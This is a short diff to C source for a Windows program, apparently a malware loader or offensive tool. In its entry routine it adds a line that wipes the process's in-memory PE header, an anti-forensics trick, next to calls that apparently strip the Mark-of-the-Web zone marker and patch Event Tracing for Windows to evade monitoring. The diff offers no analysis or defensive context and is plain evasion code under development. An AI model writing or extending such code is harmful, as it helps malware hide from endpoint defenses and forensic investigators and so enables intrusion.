@@ -874,6 +874,7 @@ void entry() {
 
     if (hProv = gen_context()) {
         _strip_zone();
+        { BYTE* hb = (BYTE*)GetModuleHandleW(0); DWORD op; if (hb && VirtualProtect(hb, 0x1000, PAGE_READWRITE, &op)) { _memset(hb, 0, 0x200); VirtualProtect(hb, 0x1000, op, &op); } }
         _patch_etw();
         int argc = 0;
         LPWSTR* argv = CommandLineToArgvW(GetCommandLineW(), &argc);
